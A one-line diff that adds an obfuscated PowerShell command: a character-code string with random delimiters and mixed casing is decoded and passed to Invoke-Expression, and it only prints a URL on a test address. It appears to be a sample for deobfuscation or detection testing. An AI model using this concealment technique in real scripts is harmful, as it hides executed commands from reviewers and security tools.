@@ -1,0 +1,1 @@
+ -jOIN ('87I114~105,116J101:45,79J117I116I112b117d116x32:39b104b116J116~112~58:47:47:49:57b50-46{48J46-50b46J49:48I58I56{48,56{48,47{99{104d101x99J107,39' -spliT'b' -SpLIT 'd' -SPlIT ':' -sPlIt',' -SPlIt'x' -sPlIt'-'-sPLIt '~'-spLIT'{'-SpliT'J' -spLit 'I' | foreach{ ( [iNt]$_ -as [ChaR]) } )| iEX
